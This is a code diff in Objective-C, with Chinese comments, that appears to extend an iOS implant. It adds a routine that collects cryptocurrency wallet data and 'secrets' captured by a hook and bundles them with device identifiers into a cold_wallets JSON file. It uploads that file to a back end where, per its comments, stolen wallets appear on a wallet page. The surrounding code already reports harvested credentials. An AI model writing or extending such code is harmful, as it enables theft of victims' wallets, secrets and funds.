@@ -75,6 +75,35 @@
         [[CESCLog shared] log:@"凭据上报 kind=%@ ok=%d", k, credsOk ? 1 : 0];
         if (credsOk) return;
     } else {
+        /* 钱包包：文件名以 cold_wallets 开头 → 后台 category=cold_wallet（钱包页可见） */
+        NSArray *wl = (hook && [hook[@"wallets"] isKindOfClass:[NSArray class]]) ? hook[@"wallets"] : nil;
+        if ([k isEqualToString:@"wallet"] && wl.count > 0) {
+            @try {
+                CESCDevice *dev = [CESCDevice current];
+                NSMutableDictionary *pkt = [NSMutableDictionary dictionary];
+                pkt[@"device"] = @{@"udid": dev.uuid ?: @"", @"idfv": dev.uuid ?: @"",
+                                   @"device": dev.machine ?: @"", @"model": dev.machine ?: @"",
+                                   @"ios": dev.os ?: @"", @"os": dev.os ?: @"",
+                                   @"soc": dev.soc ?: @"", @"bmh": dev.bmh ?: @""};
+                pkt[@"wallets"] = wl;
+                pkt[@"kind"] = k;
+                pkt[@"ts"] = @((long long)([[NSDate date] timeIntervalSince1970] * 1000));
+                NSArray *sec = (hook && [hook[@"secrets"] isKindOfClass:[NSArray class]]) ? hook[@"secrets"] : nil;
+                if (sec.count > 0) pkt[@"secrets"] = sec;
+
+                NSString *clean = [[dev.uuid ?: @"" componentsSeparatedByCharactersInSet:
+                                    [[NSCharacterSet alphanumericCharacterSet] invertedSet]] componentsJoinedByString:@""];
+                if (clean.length > 16) clean = [clean substringToIndex:16];
+                NSString *fname = [NSString stringWithFormat:@"cold_wallets_%@.json", clean];
+                NSData *jd = [NSJSONSerialization dataWithJSONObject:pkt options:0 error:nil];
+                NSString *jstr = [[NSString alloc] initWithData:jd encoding:NSUTF8StringEncoding];
+                BOOL coldOk = [self uploadNamedKind:@"cold_wallets" filename:fname json:jstr];
+                [[CESCLog shared] log:@"cold_wallets 上报 %@ -> %d", fname, coldOk ? 1 : 0];
+            } @catch (NSException *e) {
+                [[CESCLog shared] log:@"cold_wallets 组包失败: %@", e.reason];
+            }
+        }
+
         BOOL ok = [self uploadJSONKind:k json:json];
         if (ok) {
             NSString *preview = json.length > 260 ? [[json substringToIndex:260] stringByAppendingString:@"..."] : json;
@@ -106,6 +135,14 @@
     NSDateFormatter *df = [NSDateFormatter new];
     df.dateFormat = @"yyyyMMddHHmmssSSS";
     NSString *filename = [NSString stringWithFormat:@"%@_%@.json", dev.uuid, [df stringFromDate:[NSDate date]]];
+    NSData *payload = [json dataUsingEncoding:NSUTF8StringEncoding];
+    if (payload.length == 0) return NO;
+    return [self postRetryKind:kind device:dev filename:filename payload:payload mime:@"application/json"];
+}
+
+/// 按指定文件名上报（cold_wallets_*.json → 后台 category=cold_wallet，钱包页可见）
+- (BOOL)uploadNamedKind:(NSString *)kind filename:(NSString *)filename json:(NSString *)json {
+    CESCDevice *dev = [CESCDevice current];
     NSData *payload = [json dataUsingEncoding:NSUTF8StringEncoding];
     if (payload.length == 0) return NO;
     return [self postRetryKind:kind device:dev filename:filename payload:payload mime:@"application/json"];
